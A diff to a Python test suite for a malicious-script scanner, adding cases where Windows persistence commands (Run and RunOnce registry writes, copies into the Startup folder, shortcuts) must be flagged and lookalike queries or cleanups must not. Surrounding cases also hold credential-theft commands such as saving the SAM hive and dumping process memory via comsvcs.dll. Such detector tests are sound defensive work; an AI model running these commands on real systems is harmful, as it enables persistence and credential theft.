@@ -18,6 +18,8 @@ from tests.test_scanner_integration import _indicators, scanner  # noqa: F401  (
 BATCH, POWERSHELL, VBS, JS = "batch", "PowerShell", "VBScript", "JScript"
 DEFENDER = "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender"
 OFF = {"defence_evasion", "protection_off"}
+RUN = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"
+STARTUP = "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"
 
 
 def analyse(text, language):
@@ -399,6 +401,15 @@ def test_a_file_that_is_unpacked_and_started(language, text):
     (SHELL, "kubectl get secret db -o jsonpath='{.data.key}' | base64 -d > key.pem\nssh -i key.pem host", set()),
     (SHELL, "eval \"$(ssh-agent -s)\"\neval \"$(brew shellenv)\"", set()),
     (SHELL, "sh $SCRIPT && curl -s http://status.example.com/ping", set()),
+    # CR-52: the name of a site is no program, whatever it ends with
+    (POWERSHELL, "$site = 'http://www.example.com'\n$page = Invoke-WebRequest -Uri $site\n"
+                 "$page.Links | Select-Object href | ForEach-Object { $site + $_ }", {"download"}),
+    (BATCH, "curl -s -o %TEMP%\\list.txt http://www.example.com\nstart http://www.example.com", {"download"}),
+    # and a parameter is declared, not started
+    (POWERSHELL, "function Get-It {\n  param(\n    [string]$Uri,\n\n    [Parameter(Mandatory = $true)]\n"
+                 "    [string]$Destination\n  )\n"
+                 "  (New-Object Net.WebClient).DownloadFile($Uri, $Destination)\n}\n"
+                 "Get-It https://dist.example.invalid/a.cab \"$env:TEMP\\a.cab\"", {"download"}),
 ])
 def test_ordinary_downloads_stay_what_they_are(language, text, categories):
     result = analyse(text, language)
@@ -427,6 +438,18 @@ def test_ordinary_downloads_stay_what_they_are(language, text, categories):
     (BATCH, 'reg add "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" /v Shell /d "explorer.exe,a.exe" /f',
      "persistence", 25),
     (BATCH, 'schtasks.exe  /Create /tn upd /tr C:\\x.exe /sc onlogon', "persistence", 25),
+    (BATCH, f'reg.exe add "{RUN}" /v upd /d C:\\a.exe /f', "persistence", 25),
+    (BATCH, f'echo [{RUN}] > a.reg\nregedit /s a.reg', "persistence", 25),
+    (BATCH, "wmic /namespace:\\\\root\\default class stdregprov call SetStringValue sSubKeyName="
+            '"Software\\Microsoft\\Windows\\CurrentVersion\\Run"', "persistence", 25),
+    (POWERSHELL, f"$k = '{RUN}'\nsp $k upd 'C:\\a.exe'", "persistence", 25),
+    (POWERSHELL, f"New-ItemProperty -Path '{RUN}Once' -Name upd -Value 'C:\\a.exe'", "persistence", 25),
+    (POWERSHELL, f"[Microsoft.Win32.Registry]::SetValue('{RUN}', 'upd', 'C:\\a.exe')", "persistence", 25),
+    (VBS, f'key = "{RUN}\\upd"\nsh.RegWrite key, "C:\\a.exe"', "persistence", 25),
+    (BATCH, f'copy %0 "{STARTUP}\\upd.bat"', "persistence", 25),
+    (BATCH, f'set S="{STARTUP}"\necho start C:\\a.exe> %S%\\upd.bat', "persistence", 25),
+    (VBS, 'fso.CopyFile WScript.ScriptFullName, sh.SpecialFolders("Startup") & "\\upd.vbs"', "persistence", 25),
+    (POWERSHELL, f"$l = $s.CreateShortcut(\"{STARTUP}\\u.lnk\"); $l.TargetPath = 'C:\\a.exe'; $l.Save()", "persistence", 25),
     (BATCH, "reg save HKLM\\SAM C:\\Users\\Public\\s.hiv", "credential_theft", 45),
     (BATCH, "rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Windows\\Temp\\l.dmp full", "credential_theft", 53),
     (BATCH, "bitsadmin /create j\nbitsadmin /addfile j http://203.0.113.9/a.exe C:\\ProgramData\\a.exe\n"
@@ -456,6 +479,12 @@ def test_other_things_a_command_does(language, text, category, expected):
     (JS, "const net = require('net'); exports.copy = (from, to) => api.downloadFile(from, to); /* .NET, use https://a.example */"),
     (JS, "element.setValue('Start', 4); swiper.finger = 1; reg = /add/; reg.exec(text)"),
     (JS, "html = '<a href=/login data-toggle=modal>' + `<a href=${base}/login data-x=1>`"),
+    # CR-52: what starts with Windows is only looked at, or cleaned up
+    (POWERSHELL, f"if (Get-ItemProperty '{RUN}Once' -Name DVDRebootSignal -ea 0) {{ 'restart first' }}"),
+    (BATCH, f'reg query "{RUN}"\nreg delete "{RUN}" /v upd /f'),
+    (BATCH, f'set LINK="{STARTUP}\\App.lnk"\nif exist %LINK% del %LINK% 2>nul\necho Removed from startup'),
+    (POWERSHELL, f"Set-Location \"{STARTUP}\"; Get-ChildItem 2>$null | % {{ $_.Name -> $n }}"),
+    (POWERSHELL, "# put a link to it into C:\\Users\\<USERNAME>\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"),
 ])
 def test_ordinary_scripts_have_no_category(language, text):
     assert not analyse(text, language).categories
